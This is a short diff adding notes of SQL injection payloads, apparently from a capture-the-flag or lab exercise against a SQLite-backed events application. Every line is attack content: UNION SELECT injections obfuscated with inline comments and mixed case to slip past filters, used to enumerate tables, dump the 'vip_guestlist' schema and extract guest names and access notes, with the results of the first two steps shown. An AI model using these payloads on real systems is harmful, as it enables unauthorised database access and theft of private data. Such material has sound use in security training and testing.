@@ -1,0 +1,10 @@
+1)
+1001/**/UnIoN/**/SeLeCt/**/GROUP_CONCAT(name),2,3,4,5,6,7,8,9,10,11,12/**/FrOm/**/sqlite_master/**/WhErE/**/type='table'
+result: events,sqlite_sequence,reservations,vip_guestlist
+
+2) 
+1001/**/UnIoN/**/SeLeCt/**/sql,2,3,4,5,6,7,8,9,10,11,12/**/FrOm/**/sqlite_master/**/WhErE/**/name='vip_guestlist'
+result: CREATE TABLE vip_guestlist ( id INTEGER PRIMARY KEY AUTOINCREMENT, event_id INTEGER NOT NULL, guest_name TEXT NOT NULL, access_note TEXT NOT NULL, FOREIGN KEY (event_id) REFERENCES events(id) )
+
+3)
+1001/**/UnIoN/**/SeLeCt/**/guest_name,access_note,3,4,5,6,7,8,9,10,11,12/**/FrOm/**/vip_guestlist
